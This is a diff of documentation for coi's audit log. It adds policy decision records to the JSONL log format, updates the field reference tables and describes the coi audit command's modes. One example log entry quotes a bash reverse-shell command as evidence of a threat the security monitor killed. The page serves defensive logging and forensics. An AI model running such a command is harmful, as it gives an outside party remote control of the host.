@@ -1,55 +1,77 @@
 # Audit Log
 
-Coi records security events to a structured, host-side audit log (JSON Lines), and exposes them live with the `coi audit` command. The log is the forensic record of what the security monitor saw during a session — it lives on the host, persists after the container is gone, and is queryable with standard tools (`jq`, `grep`).
+Coi records its policy decisions and security events to a structured, host-side audit log (JSON Lines), and exposes them with the `coi audit` command. The log is the forensic record of what coi decided when it set up the container and what the security monitor saw during a session — it lives on the host, persists after the container is gone, and is queryable with standard tools (`jq`, `grep`).
 
-For the detection engine that produces these events (threat levels, automated pause/kill, nftables monitoring), see [Security Monitoring](Security-Monitoring).
+For the detection engine that produces the threat events (threat levels, automated pause/kill, nftables monitoring), see [Security Monitoring](Security-Monitoring).
 
 ## On-Disk Audit Logs
 
-All security events are logged to `~/.coi/audit/<container-name>.jsonl`:
+Threat events from the security monitor are logged to `~/.coi/audit/<container-name>.jsonl`:
 
 ```json
 {"id":"6f3f9db2-4c7a-4a1e-9b8e-2d1c0a5e7f41","timestamp":"2026-02-18T10:23:45.123456789Z","level":"critical","category":"process","title":"Reverse shell detected","description":"Process 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1' (PID 4321) matches reverse shell pattern 'bash -i'","evidence":{"process":{"pid":4321,"command":"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1","user":"code","pattern":"bash -i","indicators":["bash -i"]}},"action":"killed"}
 {"id":"2c8e1a44-0d5b-4f7c-a3e9-8b6f2d190c57","timestamp":"2026-02-18T10:24:01.005432100Z","level":"high","category":"filesystem","title":"Large workspace write detected","description":"Write 100.00 MB at 25.00 MB/sec (threshold: 50.00 MB)","evidence":{"file_write":{"write_bytes_mb":100,"write_rate_mb_per_sec":25,"threshold_mb":50,"duration":"4s"}},"action":"paused"}
-{"id":"9b1d7e02-5a3c-4c8f-b6d4-0e2a8c471f36","timestamp":"2026-02-18T10:25:30.892017400Z","level":"high","category":"network","title":"Unexpected network connection","description":"Connection to 192.168.1.100:22: private network address","evidence":{"network":{"connection":{"protocol":"tcp","local_addr":"10.47.62.5:51234","remote_addr":"192.168.1.100:22","state":"ESTABLISHED","suspicious":true,"suspect_reason":"private network address"},"reason":"private network address","remote_host":"192.168.1.100"}},"action":"alerted"}
+{"id":"9b1d7e02-5a3c-4c8f-b6d4-0e2a8c471f36","timestamp":"2026-02-18T10:25:30.892017400Z","level":"high","category":"network","title":"Unexpected network connection","description":"Connection to 192.168.1.100:22: Private address (should be blocked by firewall)","evidence":{"network":{"connection":{"protocol":"tcp","local_addr":"10.47.62.5:51234","remote_addr":"192.168.1.100:22","state":"ESTABLISHED","suspicious":true,"suspect_reason":"Private address (should be blocked by firewall)"},"reason":"Private address (should be blocked by firewall)","remote_host":"192.168.1.100"}},"action":"alerted"}
 ```
 
-Network events from nftables are logged separately to `~/.coi/audit/<container-name>-nft.jsonl`.
+The nftables monitor logs separately to `~/.coi/audit/<container-name>-nft.jsonl`. It records only the connections it flags as threats, not every connection.
 
-Besides threat events, `<container-name>.jsonl` also contains one monitoring snapshot per poll interval (`timestamp`, `container`, `network`, `processes`, `filesystem`, `resources`, `threats`). Snapshots embed the threats detected in that poll, so a plain `grep` on `"level"` matches them too. To select only threat events:
+Besides threat events, `<container-name>.jsonl` also contains [policy decision records](#policy-decision-records) and one monitoring snapshot per poll interval (`timestamp`, `container`, `network`, `processes`, `filesystem`, `resources`, `threats`). Snapshots embed the threats detected in that poll, so a plain `grep` on `"level"` matches them too. To select only threat events:
 
 ```bash
-jq -c 'select(.id != null)' ~/.coi/audit/<container-name>.jsonl
+jq -c 'select(.id != null and .category != "policy")' ~/.coi/audit/<container-name>.jsonl
 ```
+
+### Policy Decision Records
+
+When coi sets up a container, it writes one record per policy decision to `~/.coi/audit/<container-name>.jsonl`, also when security monitoring is off. `coi shell` and `coi run` record every point in the table below; `coi container launch` and `coi container start` record the network policy they apply to a coi container.
+
+```json
+{"id":"3a7c9e15-2b4d-4f86-a0c1-7d5e8b2f9a63","timestamp":"2026-02-18T10:20:01.512345678Z","level":"info","category":"policy","title":"Network policy applied","description":"allowlist mode: only allowed_domains reachable","evidence":{"policy":{"point":"network_policy","resource":"allowlist","network":{"mode":"allowlist","allowed_domains":["api.anthropic.com","github.com"],"allow_local_network_access":false,"allow_host_access":false,"block_private_networks":true,"block_metadata_endpoint":true}}},"action":"applied"}
+```
+
+A policy record has the threat-event fields (see [Audit Log Field Reference](#audit-log-field-reference)) with `level` `info`, `category` `policy`, the reason in `description`, `action` `applied` or `refused`, and `evidence.policy`:
+
+| `evidence.policy.point` | Recorded for | `action` | `resource` |
+|-------|-------------|-------------|-------------|
+| `trust_gate` | Each mount, socket, credential or port from an untrusted project config that coi drops because it is not approved with `coi trust` (see [Port Publishing](Port-Publishing#security-model)); each such mount that a reused persistent container still has from when it was created, until the container is recreated | `refused` (dropped), `applied` (kept) | `<host path> -> <container path>`, or the port |
+| `untrusted_config` | Each setting refused from an untrusted project config or profile | `refused` | The setting, e.g. `network.mode=open` |
+| `protected_path` | Each protected path coi mounts read-only or refuses to mount, also in a worktree's git common dir. A protected path a `secret_paths` mask covers has no device of its own; coi records it as `applied` unless it is a symlink or is absent (except an absent `.git/hooks` when `.git` is a dir). Outside a mask, coi records an absent path as `applied` only when it creates it. Which paths coi creates, skips or masks: see [Security Best Practices](Security-Best-Practices#how-it-works) | `applied` or `refused` | The path, relative to the workspace; a git common-dir path is absolute |
+| `network_policy` | The network policy applied | `applied` | The network mode |
+
+`evidence.policy.source` is the untrusted config file that set the resource (`trust_gate` and `untrusted_config`). `evidence.policy.network` (`network_policy` only) holds the policy the firewall rules enforce, not the raw config values: `mode`, `allowed_domains`, `allowed_ports`, `allow_local_network_access`, `allow_host_access`, `block_private_networks` and `block_metadata_endpoint`.
+
+Monitor pause and kill records are threat events, not policy records. No policy record is written for a firewall verdict on a connection or for a write denied inside the container. A connection appears in `<container-name>-nft.jsonl` only when the nftables monitor flags it.
 
 ### Audit Log Field Reference
 
-Every JSONL threat event contains these fields:
+Every JSONL threat event and policy record contains these fields:
 
 | Field | Type | Description |
 |-------|------|-------------|
 | `id` | string | Unique event ID (UUID) |
 | `timestamp` | string | RFC 3339 UTC timestamp of the event |
-| `level` | string | Threat level: `info`, `warning`, `high`, or `critical` |
-| `category` | string | Event category: `process`, `network`, `filesystem`, `environment`, `auth`, `proc_event`, or a sensitive-file category such as `credential_access` / `persistence` |
+| `level` | string | Level: `info`, `warning`, `high`, or `critical`; always `info` for policy records |
+| `category` | string | Event category: `process`, `network`, `filesystem`, `environment`, `auth`, `proc_event`, or a sensitive-file category such as `credential_access` / `persistence`; `policy` for policy records |
 | `title` | string | Short summary, e.g. `Reverse shell detected` |
 | `description` | string | Detailed explanation (command, PID, byte counts, destination, ...) |
-| `action` | string | Response taken: `logged`, `alerted`, `paused`, `killed`, `logged (already paused)`, or `deduplicated` (repeat of a recently alerted threat) |
-| `evidence` | object | Nested, threat-specific supporting data — exactly one sub-object is set per event |
+| `action` | string | Response taken: `logged`, `alerted`, `paused`, `killed`, `logged (already paused)`, or `deduplicated` (repeat of a recently alerted threat); `applied` or `refused` for policy records |
+| `evidence` | object | Nested supporting data — exactly one sub-object is set per event |
 
-Evidence sub-objects (typed per threat kind, serialized with `omitempty`):
+Evidence sub-objects (typed per threat kind or policy record, serialized with `omitempty`):
 
 | Evidence key | Emitted for | Example fields |
 |-------|-------------|-------------|
 | `evidence.process` | Suspicious processes and environment scanning | `pid`, `command`, `pattern`, `indicators` |
 | `evidence.network` | Unexpected network connections | `connection` (with `protocol`, `local_addr`, `remote_addr`, `state`), `reason`, `remote_host` |
-| `evidence.filesystem` | Large workspace reads | `read_bytes_mb`, `read_rate_mb_per_sec`, `threshold_mb` |
-| `evidence.file_write` | Large workspace writes | `write_bytes_mb`, `write_rate_mb_per_sec`, `threshold_mb` |
+| `evidence.filesystem` | Large workspace reads (large container I/O reads where coi cannot tell the workspace disk apart) | `read_bytes_mb`, `read_rate_mb_per_sec`, `threshold_mb` |
+| `evidence.file_write` | Large workspace writes (large container I/O writes where coi cannot tell the workspace disk apart) | `write_bytes_mb`, `write_rate_mb_per_sec`, `threshold_mb` |
 | `evidence.sensitive_file` | Sensitive-file access (fanotify) | `path`, `access`, `pid` |
 | `evidence.process_count` | Fork-bomb / spawn-rate spikes | `count`, `threshold`, `delta` |
 | `evidence.auth_log` | auth.log / syslog pattern matches | `log_file`, `line`, `pattern` |
 | `evidence.proc_event` | Netlink PROC_EVENTS detections | `pid`, `command`, `pattern` |
 | `evidence.disk_space` | `/tmp` over 80% full (WARNING) | `tmp_used_mb`, `tmp_total_mb`, `tmp_used_percent` |
+| `evidence.policy` | Policy decision records | `point`, `resource`, `source`, `network` (see [Policy Decision Records](#policy-decision-records)) |
 
 NFT network events (written to `<container-name>-nft.jsonl`) use the same threat-event schema as above, with `evidence.network` populated: `connection.protocol`, `connection.local_addr` (container source IP:port), `connection.remote_addr` (destination IP:port), `reason` (e.g. `TCP connection to 1.2.3.4:4444`), and `remote_host`.
 
@@ -78,7 +100,7 @@ cat ~/.coi/audit/coi-abc123-1.jsonl | grep '"level":"critical"'
 
 `--watch` works only with text output: `--watch` with `--format json` (or `--json`) exits with code 2 and `--format json is not supported with --watch`.
 
-## `coi audit` — Live Threat-Event Streaming
+## `coi audit` — Policy Decisions and Threat Events
 
 `coi audit` exposes the audit stream as JSON Lines on stdout, ready to pipe into a SIEM, `jq`, or a flat file.
 
@@ -103,7 +125,7 @@ coi audit --file ./session.jsonl --follow
 
 ### Two Operating Modes
 
-**Dump mode** (default, no `--follow`): reads `~/.coi/audit/<container>.jsonl` written by the security monitoring daemon and prints it to stdout. Use this to review historical events after a session ends.
+**Dump mode** (default, no `--follow`): reads `~/.coi/audit/<container>.jsonl` and prints it to stdout: the policy records coi wrote when it set up the container and, with monitoring enabled, the security monitoring daemon's threat events and snapshots. Use this to review historical events after a session ends. For a container without this log, `coi audit` fails with `no audit log found for container <name> (coi writes it when it sets up the container's session or network; use --follow for live in-container events)`.
 
 **Follow mode** (`--follow`): pushes a small POSIX-sh collector into the running container via `incus exec` and streams live events as they happen. No daemon is installed — the collector exits when `coi audit` is interrupted. Requires the container to be running.
 
@@ -111,7 +133,7 @@ coi audit --file ./session.jsonl --follow
 
 ### Event Format
 
-Dump mode prints the host-side log's threat events and snapshots as-is (see [On-Disk Audit Logs](#on-disk-audit-logs)). Follow mode (and a replayed `--follow` recording) emits collector events as JSON Lines (one object per line), where the `type` field identifies the event source:
+Dump mode prints the host-side log's policy records, threat events and snapshots as-is (see [On-Disk Audit Logs](#on-disk-audit-logs)). Follow mode (and a replayed `--follow` recording) emits collector events as JSON Lines (one object per line), where the `type` field identifies the event source:
 
 | `type` | Source | Key fields |
 |--------|--------|------------|
